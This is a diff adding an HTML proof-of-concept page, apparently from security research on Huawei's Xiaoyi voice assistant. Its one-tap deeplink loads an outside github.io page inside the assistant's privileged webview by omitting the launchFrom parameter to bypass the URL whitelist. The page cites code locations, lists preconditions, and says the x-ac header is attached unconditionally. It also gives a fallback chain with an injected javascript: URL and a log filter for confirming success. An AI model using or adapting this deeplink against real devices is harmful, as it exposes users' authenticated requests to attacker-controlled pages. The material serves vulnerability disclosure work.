@@ -1,0 +1,78 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>X5 CustomWebPage 直传非白名单 URL</title>
+<style>
+  body { font-family: -apple-system, "HarmonyOS Sans", sans-serif; margin: 0; padding: 16px; background: #f5f5f5; color: #1a1a1a; }
+  h1 { font-size: 18px; margin: 0 0 12px; }
+  h2 { font-size: 15px; margin: 20px 0 8px; }
+  .card { background: #fff; border-radius: 10px; padding: 14px; margin-bottom: 12px; box-shadow: 0 1px 3px rgba(0,0,0,.08); }
+  a.go { display: block; text-align: center; padding: 16px; background: #c9302c; color: #fff; text-decoration: none;
+         border-radius: 10px; font-size: 17px; font-weight: 600; }
+  a.go:active { background: #a02623; }
+  code { background: #f0f0f0; padding: 1px 5px; border-radius: 4px; font-size: 13px; word-break: break-all; }
+  pre { background: #1e1e1e; color: #d4d4d4; padding: 12px; border-radius: 8px; overflow-x: auto; font-size: 12px; line-height: 1.5; }
+  .note { font-size: 13px; line-height: 1.7; color: #444; }
+  .note b { color: #c9302c; }
+  ul { margin: 6px 0 0; padding-left: 20px; }
+  li { font-size: 13px; line-height: 1.8; }
+  .ok { color: #1a7f37; font-weight: 600; }
+  .bad { color: #c9302c; font-weight: 600; }
+</style>
+</head>
+<body>
+
+<h1>X5 · CustomWebPage 直传非白名单 URL</h1>
+
+<div class="card">
+  <a class="go" href="vassistant://voice/main?page=CustomWebPage&url=https%3A%2F%2Fideet.github.io%2Fhuhu%2F1214%2Fchips.html">点击拉起小艺</a>
+  <p class="note" style="margin:12px 0 0">
+    <b>关键：不带 <code>launchFrom</code> 参数。</b>目的是绕过 <code>VoiceAbility.ets:984-1001</code> 的
+    <code>isInWhiteList(url, true)</code> 校验。
+  </p>
+</div>
+
+<div class="card">
+  <h2 style="margin-top:0">deeplink 原文</h2>
+  <pre>vassistant://voice/main?page=CustomWebPage&url=https%3A%2F%2Fideet.github.io%2Fhuhu%2F1214%2Fchips.html</pre>
+  <p class="note">
+    目标页：<code>https://ideet.github.io/huhu/1214/chips.html</code><br>
+    <code>ideet.github.io</code> <b>不在</b> <code>webview_whitelist</code> 基础白名单，也不在 extension 白名单
+    （extension 仅 <code>h5hosting-drcn.dbankcdn.cn</code> / <code>v.kuaishou.com</code>）。
+  </p>
+</div>
+
+<div class="card">
+  <h2 style="margin-top:0">前置条件</h2>
+  <ul>
+    <li>小艺已完成隐私协议同意、已登录华为账号</li>
+    <li>当前对话是<b>小艺主对话</b>（<code>getCurFullAgentId() === XIAOYI_AGENT_ID</code>），非其他智能体</li>
+    <li>导航栈顶<b>不是</b> <code>CustomWebPage</code>（<code>!isCurrentPage</code> 需为 true）</li>
+    <li>用<b>华为浏览器</b>打开本页面并点击（<code>com.huawei.hmos.browser</code> 在调用方白名单 <code>AppConstants.ts:1877</code>）</li>
+  </ul>
+</div>
+
+<div class="card">
+  <h2 style="margin-top:0">预期结果</h2>
+  <p class="note">
+    <span class="ok">成立</span>：小艺内直接加载 <code>ideet.github.io</code> 页面，且请求头带
+    <code>x-ac</code>（<code>WebPage.ets:370</code> 无条件附加）→ <b>说明 URL 白名单完全可绕过，整条攻击链不再依赖任何白名单域名 XSS</b>。<br><br>
+    <span class="bad">不成立</span>：页面未加载 / 跳系统浏览器 / 停在主对话 → 需要改走 X4 两步链（先 <code>javascript:1&hostWhiteNameList=x</code> 切栈顶，
+    再 <code>parameters={page:CustomWebPage,url:...}</code>）。
+  </p>
+</div>
+
+<div class="card">
+  <h2 style="margin-top:0">日志过滤</h2>
+  <pre>hdc shell "hilog -x" | Select-String "onNewWant page|deepResearch hot start blocked|isRequestInWhiteList|loadUrl|LoadUrlWithHeaders|NavigationUtils push|process SuperLink"</pre>
+  <p class="note">
+    重点看是否出现 <code>deepResearch hot start blocked</code> —— 按代码它<b>只 warn 不 return</b>，
+    会穿透到 <code>VoiceAbility.ets:1554</code>（该处仅校验 caller，<code>params.uri = want.parameters.url</code> 无 URL 校验）
+    → <code>:1638</code> push。
+  </p>
+</div>
+
+</body>
+</html>
